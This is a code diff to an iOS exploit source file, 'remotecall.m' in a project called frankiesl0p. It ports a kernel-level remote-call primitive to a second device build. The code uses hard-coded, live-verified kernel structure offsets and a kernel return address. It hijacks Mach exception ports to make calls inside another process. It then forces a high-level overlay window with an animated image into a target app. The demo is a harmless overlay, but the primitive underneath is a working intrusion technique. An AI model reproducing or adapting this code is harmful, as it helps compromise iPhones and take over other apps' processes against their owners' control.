@@ -2,7 +2,7 @@
 //  remotecall.m
 //  frankiesl0p
 //
-//  RemoteCall for iPhone12,8 / iOS 27.2.1 (24B156).
+//  RemoteCall for iPhone12,8 / 24B156 and iPhone13,1 / 24A437.
 //
 //  Step 1 (this file, self-test): validate the Mach exception path used to
 //  capture a remote function's return value.  A thread is created in our own
@@ -12,14 +12,42 @@
 //
 
 #import <Foundation/Foundation.h>
+#import <UIKit/UIKit.h>
+#import <math.h>
 #import <mach/mach.h>
 #import <mach/mach_port.h>
 #import <pthread.h>
 #import <dlfcn.h>
 #import <string.h>
+#import <stdio.h>
 #import <stdlib.h>
 #import <sys/sysctl.h>
 #import <sys/time.h>
+#import <stdarg.h>
+
+static void (^g_rcLogSink)(NSString *);
+
+void rc_set_log_sink(void (^sink)(NSString *))
+{
+    g_rcLogSink = [sink copy];
+}
+
+static void RCLog(NSString *format, ...)
+{
+    va_list args;
+    va_start(args, format);
+    NSString *line = [[NSString alloc] initWithFormat:format arguments:args];
+    va_end(args);
+    NSLog(@"%@", line);
+    void (^sink)(NSString *) = g_rcLogSink;
+    if (sink) {
+        dispatch_async(dispatch_get_main_queue(), ^{
+            sink(line);
+        });
+    }
+}
+
+#define NSLog(...) RCLog(__VA_ARGS__)
 
 #ifndef MPO_PROVISIONAL_ID_PROT_OPTOUT
 #define MPO_PROVISIONAL_ID_PROT_OPTOUT 0x8000
@@ -570,7 +598,7 @@ int frankiesl0p_rc_statetest(void)
 }
 
 // ---------------------------------------------------------------------------
-// RemoteCall core for iOS 27.2.1 (24B156, A13)
+// RemoteCall core for iOS 27 (24B156 and 24A437, A13)
 //
 // Mechanism (same as darksword's TaskRop, offsets re-measured for 27):
 //  1. A suspended syscall thread is pointed at thread_set_exception_ports()
@@ -591,15 +619,15 @@ int frankiesl0p_rc_statetest(void)
 //     fault.  Finally the original state restores the thread.
 // ---------------------------------------------------------------------------
 
-// Live-verified offsets (24B156, A13).
+// Live-verified offsets (24B156); A13/24A437 overrides live in rc_compat.m.
 #define RC_TASK_THREADS         0x50    // task.threads queue head (next at +0x50)
 #define RC_TASK_ITK_SPACE       0x310
-#define RC_TASK_EXC_GUARD       0x5ec   // task_exc_guard (32-bit)
+#define RC_TASK_EXC_GUARD       gRCTaskExcGuard // task_exc_guard (32-bit)
 #define RC_PROC_NAME            0x55c
 #define RC_THREAD_CHAIN         0x3f8   // thread.task_threads.next
 #define RC_THREAD_T_TRO         0x408
 #define RC_THREAD_MUTEX_DATA    0x430   // thread.ast(0x424)+4 = mutex, state.data at +8
-#define RC_THREAD_CTID          0x4d8   // ctid: unlock fast path reads current_thread+0x4d8 as owner
+#define RC_THREAD_CTID          gRCThreadCtid   // ctid: unlock fast path owner
 #define RC_TRO_PROC             0x18
 #define RC_TRO_TASK             0x28
 #define RC_TRO_EXC_ACTIONS      0x30
@@ -958,7 +986,7 @@ static uint64_t rc_stack_saved_state(uint64_t thread)
 // register slot in the context-saved state carries the callee's value, not
 // tro.  The frame is found by its saved return address; with
 // fp = sp+0x60 the spill sits at fp-0x48.
-#define RC_LR_AFTER_MTX_LOCK 0xfffffff00a16538cULL
+#define RC_LR_AFTER_MTX_LOCK gRCLrAfterMtxLock
 #define RC_MTX_X27_SPILL_FROM_FP (-0x48)
 
 static uint64_t rc_find_spilled_tro(uint64_t kstack)
@@ -2016,8 +2044,19 @@ static uint64_t rc_msg(rc_session *s, uint64_t recv, const char *sel,
 
 #define RC_SPILL_BYTES   80
 #define RC_SPILL_STRIDE  0x50
-#define RC_TABLE_MAX     0x140
+#define RC_TABLE_MAX     0x300
 #define RC_PHASE_PAUSE_US (12 * 1000 * 1000ULL)
+#define RC_OVERLAY_IMAGE_NAME @"overlay_photo"
+
+static CGRect rc_overlay_screen_bounds(void)
+{
+    if ([NSThread isMainThread]) return UIScreen.mainScreen.bounds;
+    __block CGRect bounds = CGRectZero;
+    dispatch_sync(dispatch_get_main_queue(), ^{
+        bounds = UIScreen.mainScreen.bounds;
+    });
+    return bounds;
+}
 
 // kern.bootsessionuuid is withheld from third-party apps on this build, so the
 // cache boot key uses the exact kern.boottime tuple instead.
@@ -2159,43 +2198,64 @@ int rc_run(void (^progress)(NSInteger stage))
     uint64_t memsetFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "memset");
     uint64_t setjmpFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "setjmp");
     if (!setjmpFn) setjmpFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "_setjmp");
-    uint64_t difftimeFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "difftime");
-    uint64_t atofFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "atof");
-    NSLog(@"[rc] demo: setjmp=%#llx difftime=%#llx atof=%#llx", setjmpFn,
-          difftimeFn, atofFn);
-    if (!g_rcMsgSend || !mallocFn || !memsetFn || !setjmpFn || !difftimeFn ||
-        !atofFn) {
+    NSLog(@"[rc] demo: setjmp=%#llx", setjmpFn);
+    if (!g_rcMsgSend || !mallocFn || !memsetFn || !setjmpFn) {
         return -1;
     }
 
     // Shared-cache constants/classes.  The linear timing function name is a
     // CFString object in the shared cache, valid in the target too.
-    void *linearSym = dlsym(RTLD_DEFAULT, "kCAMediaTimingFunctionLinear");
-    uint64_t linearName = linearSym ? *(uint64_t *)linearSym : 0;
-
     uint64_t appCls = rc_nsclass("UIApplication");
     uint64_t winCls = rc_nsclass("UIWindow");
     uint64_t imgCls = rc_nsclass("UIImage");
     uint64_t ivCls = rc_nsclass("UIImageView");
-    uint64_t cfgCls = rc_nsclass("UIImageSymbolConfiguration");
     uint64_t strCls = rc_nsclass("NSString");
     uint64_t numCls = rc_nsclass("NSNumber");
     uint64_t animCls = rc_nsclass("CABasicAnimation");
     uint64_t timingCls = rc_nsclass("CAMediaTimingFunction");
+    uint64_t vcCls = rc_nsclass("UIViewController");
     if (!appCls || !winCls || !imgCls || !ivCls || !strCls || !numCls ||
-        !animCls) {
-        NSLog(@"[rc] demo: class resolution failed");
+        !animCls || !vcCls) {
+        NSLog(@"[rc] demo: class resolution failed app=%#llx win=%#llx "
+              @"img=%#llx iv=%#llx str=%#llx num=%#llx anim=%#llx "
+              @"vc=%#llx", appCls, winCls, imgCls, ivCls, strCls,
+              numCls, animCls, vcCls);
         return -1;
     }
 
-    // String table: the @2x logo's absolute path plus animation keys.
+    // Resolve this after rc_nsclass has loaded QuartzCore.
+    void *linearSym = dlsym(RTLD_DEFAULT, "kCAMediaTimingFunctionLinear");
+    uint64_t linearName = linearSym ? *(uint64_t *)linearSym : 0;
+
+    // String table: the overlay image's absolute path plus animation keys.
     NSString *imgPath =
-        [[NSBundle mainBundle] pathForResource:@"revealer_squircle"
+        [[NSBundle mainBundle] pathForResource:RC_OVERLAY_IMAGE_NAME
                                         ofType:@"png"];
     if (!imgPath.length) {
-        NSLog(@"[rc] demo: revealer_squircle.png missing from the app bundle");
+        NSLog(@"[rc] demo: %@.png missing from the app bundle",
+              RC_OVERLAY_IMAGE_NAME);
         return -1;
     }
+
+    // overlay_photo.png is pre-scaled to 108x106 pixels so UIImage loads it
+    // as a 108x106-point sprite at scale 1 without any floating-point argument.
+    const CGFloat spriteWidth = 108.0, spriteHeight = 106.0;
+    CGRect screenBounds = rc_overlay_screen_bounds();
+    CGFloat screenWidth = CGRectGetWidth(screenBounds);
+    CGFloat screenHeight = CGRectGetHeight(screenBounds);
+    if (screenWidth < spriteWidth) screenWidth = spriteWidth;
+    if (screenHeight < spriteHeight) screenHeight = spriteHeight;
+    int minX = (int)ceil(spriteWidth / 2.0);
+    int maxX = (int)floor(screenWidth - spriteWidth / 2.0);
+    int minY = (int)ceil(spriteHeight / 2.0);
+    int maxY = (int)floor(screenHeight - spriteHeight / 2.0);
+    if (maxX <= minX) maxX = minX + 1;
+    if (maxY <= minY) maxY = minY + 1;
+    int durationX = (int)llround((double)(maxX - minX) / 140.0);
+    int durationY = (int)llround((double)(maxY - minY) / 140.0);
+    if (durationX < 1) durationX = 1;
+    if (durationY < 1) durationY = 1;
+
     char table[RC_TABLE_MAX] = {0};
     size_t len = 0;
     const char *path = imgPath.fileSystemRepresentation;
@@ -2211,10 +2271,12 @@ int rc_run(void (^progress)(NSInteger stage))
     strcpy(table + len, "x"); len += sizeof("x");
     size_t offKeyBY = len;
     strcpy(table + len, "y"); len += sizeof("y");
-    size_t offDurX = len;
-    strcpy(table + len, "2.4"); len += sizeof("2.4");
-    size_t offDurY = len;
-    strcpy(table + len, "3.2"); len += sizeof("3.2");
+    size_t offKeyWL = len;
+    strcpy(table + len, "windowLevel"); len += sizeof("windowLevel");
+    size_t offKeyDur = len;
+    strcpy(table + len, "duration"); len += sizeof("duration");
+    size_t offKeyRep = len;
+    strcpy(table + len, "repeatDuration"); len += sizeof("repeatDuration");
     size_t offStar = len;
     strcpy(table + len, "star.fill"); len += sizeof("star.fill");
     if (len > RC_TABLE_MAX) return -1;
@@ -2245,16 +2307,31 @@ int rc_run(void (^progress)(NSInteger stage))
 
     uint64_t app = rc_msg(&s, appCls, "sharedApplication", 0, 0, 0, 0, 0);
     uint64_t wins = rc_msg(&s, app, "windows", 0, 0, 0, 0, 0);
-    uint64_t host = rc_msg(&s, wins, "firstObject", 0, 0, 0, 0, 0);
+    uint64_t host = rc_msg(&s, app, "keyWindow", 0, 0, 0, 0, 0);
+    if (!host) host = rc_msg(&s, wins, "firstObject", 0, 0, 0, 0, 0);
     uint64_t scene = host ? rc_msg(&s, host, "windowScene", 0, 0, 0, 0, 0) : 0;
+    if (!scene && wins) {
+        uint64_t fallback = rc_msg(&s, wins, "firstObject", 0, 0, 0, 0, 0);
+        if (fallback && fallback != host) {
+            host = fallback;
+            scene = rc_msg(&s, host, "windowScene", 0, 0, 0, 0, 0);
+        }
+    }
     NSLog(@"[rc] demo: app=%#llx windows=%#llx host=%#llx scene=%#llx", app,
           wins, host, scene);
     if (!scene) goto out;
     uint64_t win = rc_msg(&s, winCls, "alloc", 0, 0, 0, 0, 0);
     win = rc_msg(&s, win, "initWithWindowScene:", 1, scene, 0, 0, 0);
     if (!win) goto out;
-    rc_session_call(&s, difftimeFn, (uint64_t[]){1000000, 0}, 2, 8000);
-    rc_msg(&s, win, "setWindowLevel:", 0, 0, 0, 0, 0);
+    uint64_t root = rc_msg(&s, vcCls, "new", 0, 0, 0, 0, 0);
+    if (!root) goto out;
+    rc_msg(&s, win, "setRootViewController:", 1, root, 0, 0, 0);
+    uint64_t keyWL = rc_msg(&s, strCls, "stringWithUTF8String:", 1,
+                            buf + offKeyWL, 0, 0, 0);
+    uint64_t levelNum = rc_msg(&s, numCls, "numberWithInt:", 1, 1000000,
+                               0, 0, 0);
+    if (!keyWL || !levelNum) goto out;
+    rc_msg(&s, win, "setValue:forKey:", 2, levelNum, keyWL, 0, 0);
     rc_msg(&s, win, "setUserInteractionEnabled:", 1, 0, 0, 0, 0);
     NSLog(@"[rc] demo: phase 1 done, restoring for run-loop checkin");
     rc_session_stop(&s, 8000);
@@ -2272,31 +2349,13 @@ int rc_run(void (^progress)(NSInteger stage))
         // demo still proves the chain end to end.
         uint64_t sfName = rc_msg(&s, strCls, "stringWithUTF8String:", 1,
                                  buf + offStar, 0, 0, 0);
-        uint64_t symCfg = 0;
-        if (cfgCls) {
-            rc_session_call(&s, difftimeFn, (uint64_t[]){100, 0}, 2, 8000);
-            symCfg = rc_msg(&s, cfgCls, "configurationWithPointSize:", 0,
-                            0, 0, 0, 0);
-        }
-        img = symCfg ?
-            rc_msg(&s, imgCls, "systemImageNamed:withConfiguration:", 2,
-                   sfName, symCfg, 0, 0) :
-            rc_msg(&s, imgCls, "systemImageNamed:", 1, sfName, 0, 0, 0);
+        img = sfName ? rc_msg(&s, imgCls, "systemImageNamed:", 1, sfName,
+                              0, 0, 0) : 0;
     }
     NSLog(@"[rc] demo: path=%#llx img=%#llx", pathStr, img);
     if (!img) goto out;
-    // The bundled PNG is 200x200 pixels: load it as a 2x image so the view
-    // is 100x100 points and the sprite is crisp on a 2x display.
-    if (imgCls) {
-        uint64_t cg = rc_msg(&s, img, "CGImage", 0, 0, 0, 0, 0);
-        if (cg) {
-            rc_session_call(&s, difftimeFn, (uint64_t[]){2, 0}, 2, 8000);
-            uint64_t scaled = rc_msg(&s, imgCls,
-                "imageWithCGImage:scale:orientation:", 2, cg, 0, 0, 0);
-            NSLog(@"[rc] demo: cg=%#llx scaled=%#llx", cg, scaled);
-            if (scaled) img = scaled;
-        }
-    }
+    NSLog(@"[rc] demo: dvd bounds=(%d..%d,%d..%d) sprite=108x106 "
+          @"durations=%d/%d", minX, maxX, minY, maxY, durationX, durationY);
     uint64_t iv = rc_msg(&s, ivCls, "alloc", 0, 0, 0, 0, 0);
     iv = rc_msg(&s, iv, "initWithImage:", 1, img, 0, 0, 0);
     if (!iv) goto out;
@@ -2308,9 +2367,11 @@ int rc_run(void (^progress)(NSInteger stage))
                            buf + offKeyY, 0, 0, 0);
     uint64_t animX = keyX ? rc_msg(&s, animCls, "animationWithKeyPath:", 1,
                                    keyX, 0, 0, 0) : 0;
-    uint64_t n50 = rc_msg(&s, numCls, "numberWithInt:", 1, 50, 0, 0, 0);
-    if (animX && n50) rc_msg(&s, animX, "setFromValue:", 1, n50, 0, 0, 0);
-    uint64_t n325 = rc_msg(&s, numCls, "numberWithInt:", 1, 325, 0, 0, 0);
+    uint64_t nMinX = rc_msg(&s, numCls, "numberWithInt:", 1,
+                            (uint64_t)(uint32_t)minX, 0, 0, 0);
+    if (animX && nMinX) rc_msg(&s, animX, "setFromValue:", 1, nMinX, 0, 0, 0);
+    uint64_t nMaxX = rc_msg(&s, numCls, "numberWithInt:", 1,
+                            (uint64_t)(uint32_t)maxX, 0, 0, 0);
     NSLog(@"[rc] demo: phase 2 done, restoring for run-loop checkin");
     rc_session_stop(&s, 8000);
     usleep(RC_PHASE_PAUSE_US);
@@ -2318,11 +2379,21 @@ int rc_run(void (^progress)(NSInteger stage))
     if (progress) progress(3);
 
     // ---- phase 3: configure, add, and reveal both bounces in one commit ----
-    if (animX && n325) rc_msg(&s, animX, "setToValue:", 1, n325, 0, 0, 0);
-    rc_session_call(&s, atofFn, (uint64_t[]){buf + offDurX}, 1, 8000);
-    if (animX) rc_msg(&s, animX, "setDuration:", 0, 0, 0, 0, 0);
-    rc_session_call(&s, difftimeFn, (uint64_t[]){1000000000, 0}, 2, 8000);
-    if (animX) rc_msg(&s, animX, "setRepeatDuration:", 0, 0, 0, 0, 0);
+    uint64_t keyDur = rc_msg(&s, strCls, "stringWithUTF8String:", 1,
+                             buf + offKeyDur, 0, 0, 0);
+    uint64_t keyRep = rc_msg(&s, strCls, "stringWithUTF8String:", 1,
+                             buf + offKeyRep, 0, 0, 0);
+    uint64_t repNum = rc_msg(&s, numCls, "numberWithInt:", 1, 1000000000,
+                             0, 0, 0);
+    uint64_t durXNum = rc_msg(&s, numCls, "numberWithInt:", 1,
+                              (uint64_t)(uint32_t)durationX, 0, 0, 0);
+    if (animX && nMaxX) rc_msg(&s, animX, "setToValue:", 1, nMaxX, 0, 0, 0);
+    if (animX && keyDur && durXNum) {
+        rc_msg(&s, animX, "setValue:forKey:", 2, durXNum, keyDur, 0, 0);
+    }
+    if (animX && keyRep && repNum) {
+        rc_msg(&s, animX, "setValue:forKey:", 2, repNum, keyRep, 0, 0);
+    }
     if (animX) rc_msg(&s, animX, "setAutoreverses:", 1, 1, 0, 0, 0);
     uint64_t timing = 0;
     if (timingCls && linearName) {
@@ -2341,13 +2412,20 @@ int rc_run(void (^progress)(NSInteger stage))
     // ran, while the Y animation added together with setHidden: did).
     uint64_t animY = keyY ? rc_msg(&s, animCls, "animationWithKeyPath:", 1,
                                    keyY, 0, 0, 0) : 0;
-    if (animY && n50) rc_msg(&s, animY, "setFromValue:", 1, n50, 0, 0, 0);
-    uint64_t n617 = rc_msg(&s, numCls, "numberWithInt:", 1, 617, 0, 0, 0);
-    if (animY && n617) rc_msg(&s, animY, "setToValue:", 1, n617, 0, 0, 0);
-    rc_session_call(&s, atofFn, (uint64_t[]){buf + offDurY}, 1, 8000);
-    if (animY) rc_msg(&s, animY, "setDuration:", 0, 0, 0, 0, 0);
-    rc_session_call(&s, difftimeFn, (uint64_t[]){1000000000, 0}, 2, 8000);
-    if (animY) rc_msg(&s, animY, "setRepeatDuration:", 0, 0, 0, 0, 0);
+    uint64_t nMinY = rc_msg(&s, numCls, "numberWithInt:", 1,
+                            (uint64_t)(uint32_t)minY, 0, 0, 0);
+    if (animY && nMinY) rc_msg(&s, animY, "setFromValue:", 1, nMinY, 0, 0, 0);
+    uint64_t nMaxY = rc_msg(&s, numCls, "numberWithInt:", 1,
+                            (uint64_t)(uint32_t)maxY, 0, 0, 0);
+    uint64_t durYNum = rc_msg(&s, numCls, "numberWithInt:", 1,
+                              (uint64_t)(uint32_t)durationY, 0, 0, 0);
+    if (animY && nMaxY) rc_msg(&s, animY, "setToValue:", 1, nMaxY, 0, 0, 0);
+    if (animY && keyDur && durYNum) {
+        rc_msg(&s, animY, "setValue:forKey:", 2, durYNum, keyDur, 0, 0);
+    }
+    if (animY && keyRep && repNum) {
+        rc_msg(&s, animY, "setValue:forKey:", 2, repNum, keyRep, 0, 0);
+    }
     if (animY) rc_msg(&s, animY, "setAutoreverses:", 1, 1, 0, 0, 0);
     if (animY && timing) {
         rc_msg(&s, animY, "setTimingFunction:", 1, timing, 0, 0, 0);
@@ -2361,8 +2439,22 @@ int rc_run(void (^progress)(NSInteger stage))
         rc_msg(&s, layer, "addAnimation:forKey:", 2, animY, keyBY, 0, 0);
     }
     rc_msg(&s, win, "setHidden:", 1, 0, 0, 0, 0);
-    ok = 1;
-    NSLog(@"[rc] demo: overlay installed win=%#llx iv=%#llx", win, iv);
+    rc_msg(&s, win, "makeKeyAndVisible", 0, 0, 0, 0, 0);
+    uint64_t hiddenNow = rc_msg(&s, win, "isHidden", 0, 0, 0, 0, 0);
+    uint64_t ivWindow = rc_msg(&s, iv, "window", 0, 0, 0, 0, 0);
+    uint64_t ivSuper = rc_msg(&s, iv, "superview", 0, 0, 0, 0, 0);
+    uint64_t winScene = rc_msg(&s, win, "windowScene", 0, 0, 0, 0, 0);
+    NSLog(@"[rc] demo: reveal win=%#llx iv=%#llx hidden=%llu "
+          @"winScene=%#llx ivWindow=%#llx ivSuper=%#llx", win, iv, hiddenNow,
+          winScene, ivWindow, ivSuper);
+    if (hiddenNow != 0) {
+        rc_msg(&s, win, "setHidden:", 1, 0, 0, 0, 0);
+        hiddenNow = rc_msg(&s, win, "isHidden", 0, 0, 0, 0, 0);
+        NSLog(@"[rc] demo: reveal retry hidden=%llu", hiddenNow);
+    }
+    ok = (hiddenNow == 0 && ivSuper != 0 && ivWindow != 0) ? 1 : 0;
+    NSLog(@"[rc] demo: overlay installed win=%#llx iv=%#llx ok=%d", win, iv,
+          ok);
 
 out:
     if (s.exPort) {
